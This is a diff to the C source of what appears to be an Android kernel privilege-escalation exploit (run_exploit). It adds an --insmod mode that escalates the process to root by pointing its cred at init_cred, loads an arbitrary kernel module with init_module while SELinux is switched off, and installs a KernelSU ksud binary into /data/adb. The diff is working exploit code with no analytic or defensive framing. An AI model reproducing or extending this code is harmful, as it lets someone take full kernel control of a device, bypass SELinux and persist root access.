@@ -18,6 +18,8 @@ static void usage(const char *prog) {
   printf("  --restore-bootid      restore boot_id ctl_table.data after a crash\n\n");
   printf("  --escalate            leak our task (perf __schedule) and point its\n"
          "                        real_cred/cred at init_cred; proves getuid()==0\n\n");
+  printf("  --insmod PATH         escalate (init_cred: full caps), then\n"
+         "                        finit_module PATH in this process\n\n");
   printf("  --simple-root         keep the shell SID, edit our uid/gid, then\n"
          "                        commit a private root cred with setresuid()\n\n");
   printf("  --bench N             N independent single-attempt pointer writes,\n"
@@ -88,6 +90,116 @@ static int parse_u64(const char *s, uint64_t *out) {
   return 1;
 }
 
+/* --insmod: read the module image while the shell SID is still current
+   (after escalate the cred is init_cred -> u:r:kernel:s0 and SELinux denies
+   using shell-labelled fds/paths).  The load itself uses init_module(buf,
+   len, "") which needs no fd. */
+#ifndef __NR_init_module
+#define __NR_init_module 105
+#endif
+static void *insmod_read_file(const char *path, size_t *out_len) {
+  int fd = open(path, O_RDONLY);
+  if (fd < 0) {
+    pr_warning("insmod: open %s errno=%d\n", path, errno);
+    return NULL;
+  }
+  struct stat st;
+  if (fstat(fd, &st) != 0 || st.st_size <= 0) {
+    pr_warning("insmod: stat %s errno=%d\n", path, errno);
+    close(fd);
+    return NULL;
+  }
+  size_t len = (size_t)st.st_size;
+  unsigned char *buf = malloc(len);
+  if (!buf) {
+    close(fd);
+    return NULL;
+  }
+  size_t got = 0;
+  while (got < len) {
+    ssize_t n = read(fd, buf + got, len - got);
+    if (n <= 0) {
+      break;
+    }
+    got += (size_t)n;
+  }
+  close(fd);
+  if (got != len) {
+    pr_warning("insmod: short read %zu/%zu\n", got, len);
+    free(buf);
+    return NULL;
+  }
+  *out_len = len;
+  return buf;
+}
+
+static int insmod_init_module(void *buf, size_t len) {
+  errno = 0;
+  long rc = syscall(__NR_init_module, buf, len, "");
+  int e = errno;
+  /* After the escalate the cred is init_cred -> u:r:kernel:s0 and SELinux
+     denies using the shell-labelled log/stdout fds.  The process name (comm)
+     is still visible in ps, so encode the result there. */
+  char nm[16];
+  if (rc == 0) {
+    snprintf(nm, sizeof(nm), "gl_ok");
+    (void)prctl(PR_SET_NAME, nm, 0, 0, 0);
+    return 1;
+  }
+  snprintf(nm, sizeof(nm), "gl_e%d", e);
+  (void)prctl(PR_SET_NAME, nm, 0, 0, 0);
+  return 0;
+}
+
+/* Runs right after init_module while selinux_state.initialized is still 0
+   (allow-all) and our cred is uid 0 (from slide_run_ksu_cred_prep), so the
+   root-only /data/adb can be written: install ksud where the kernel module
+   expects it (KSUD_PATH /data/adb/ksud). */
+static void ksu_install_ksud(void) {
+  static const char *src = "/data/local/tmp/ksud332b";
+  static const char *dst = "/data/adb/ksud";
+  (void)mkdir("/data/adb", 0700);
+  (void)mkdir("/data/adb/ksu", 0700);
+  (void)mkdir("/data/adb/ksu/bin", 0700);
+  int in = open(src, O_RDONLY);
+  if (in < 0) {
+    pr_warning("ksuinstall: open %s errno=%d\n", src, errno);
+    return;
+  }
+  int out = open(dst, O_WRONLY | O_CREAT | O_TRUNC, 0755);
+  if (out < 0) {
+    pr_warning("ksuinstall: open %s errno=%d\n", dst, errno);
+    close(in);
+    return;
+  }
+  char buf[65536];
+  size_t total = 0;
+  ssize_t n;
+  int okcopy = 1;
+  while ((n = read(in, buf, sizeof(buf))) > 0) {
+    ssize_t off = 0;
+    while (off < n) {
+      ssize_t w = write(out, buf + off, (size_t)(n - off));
+      if (w <= 0) {
+        okcopy = 0;
+        break;
+      }
+      off += w;
+    }
+    if (!okcopy) break;
+    total += (size_t)n;
+  }
+  close(in);
+  close(out);
+  (void)chmod(dst, 0755);
+  if (okcopy) {
+    pr_success("ksuinstall: %s -> %s (%zu bytes)\n", src, dst, total);
+  } else {
+    pr_warning("ksuinstall: copy failed after %zu bytes errno=%d\n", total,
+               errno);
+  }
+}
+
 int run_exploit(int argc, char **argv) {
   /* defaults */
   g_opts.kaslr_base = 0;
@@ -112,6 +224,7 @@ int run_exploit(int argc, char **argv) {
   g_opts.verify_all = 0;
   g_opts.restore_bootid = 0;
   g_opts.escalate = 0;
+  g_opts.insmod_path = NULL;
   g_opts.simple_root = 0;
   g_opts.bench = 0;
   g_opts.harden = 0;
@@ -213,6 +326,11 @@ int run_exploit(int argc, char **argv) {
       g_opts.restore_bootid = 1;
     } else if (!strcmp(a, "--escalate")) {
       g_opts.escalate = 1;
+    } else if (!strcmp(a, "--insmod")) {
+      if (!(v = opt_value(argc, argv, &i))) {
+        return 2;
+      }
+      g_opts.insmod_path = v;
     } else if (!strcmp(a, "--simple-root")) {
       g_opts.simple_root = 1;
     } else if (!strcmp(a, "--bench")) {
@@ -313,6 +431,33 @@ int run_exploit(int argc, char **argv) {
     ok = slide_run_harden();
   } else if (g_opts.simple_root) {
     ok = slide_run_simple_root();
+  } else if (g_opts.insmod_path) {
+    size_t insmod_len = 0;
+    void *insmod_buf = insmod_read_file(g_opts.insmod_path, &insmod_len);
+    if (!insmod_buf) {
+      pr_warning("insmod: cannot read %s\n", g_opts.insmod_path);
+      return 2;
+    }
+    /* sigoff first (shell SID: the child can log); then escalate, after
+       which the process is u:r:kernel:s0 and must not touch shell fds. */
+    (void)slide_run_insmod_prep();
+    ok = slide_run_ksu_cred_prep();
+    if (ok) {
+      ok = insmod_init_module(insmod_buf, insmod_len);
+      if (ok) {
+        ksu_install_ksud();
+        /* restore selinux_state.initialized = 1 right away: zygote dies on
+           the next app fork while it is 0. */
+        (void)slide_run_selinux_restore();
+      }
+    }
+    /* Same as su_run_server: never exit after escalate (the exit-time futex
+       walk can panic on stale overlay state).  Park instead. */
+    pr_info("insmod: parking (no exit walk)\n");
+    fflush(NULL);
+    for (;;) {
+      pause();
+    }
   } else if (g_opts.escalate) {
     ok = slide_run_escalate();
   } else if (g_opts.verify_all) {
